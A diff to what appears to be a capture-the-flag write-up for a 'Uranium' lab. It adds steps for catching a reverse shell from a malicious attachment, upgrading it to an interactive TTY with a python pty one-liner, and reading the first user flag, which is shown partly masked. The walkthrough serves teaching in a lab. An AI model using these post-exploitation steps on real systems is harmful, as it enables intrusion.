@@ -218,6 +218,36 @@ hakanbey@uranium:~\$
 ![Reverse Shell Connection](./PoC/Screenshot_110.png)
 *Figure 4: Netcat listener on port `1234` successfully catching the incoming reverse shell connection as `hakanbey@uranium`.*
 
+### Step 6: Receive Reverse Shell & Stabilize TTY
+
+Once the target executes the malicious attachment, a reverse shell connection as `hakanbey` is established on our Netcat listener. To upgrade the basic shell into a fully interactive TTY shell, run the following commands:
+
+```bash
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+export TERM=xterm
+```
+
+### Step 7: Retrieve the First User Flag (`user_1.txt`)
+
+List the contents of the home directory and read the `user_1.txt` file to capture the first flag:
+
+```bash
+ls
+cat user_1.txt
+```
+
+**Output:**
+```text
+chat_with_kral4  mail_file  user_1.txt
+thm{2aa50e58fa8224421***************e}
+```
+
+### 📸 Proof of Concept (PoC):
+![Reverse Shell and User 1 Flag](./PoC/Screenshot_10.png)
+*Figure 4: Establishing a reverse shell as `hakanbey`, stabilizing the TTY shell, and capturing `user_1.txt`.*
+
+
+
 ## 3. Lateral Movement (`hakanbey` → `kral4`)
 
 ### PCAP Forensics
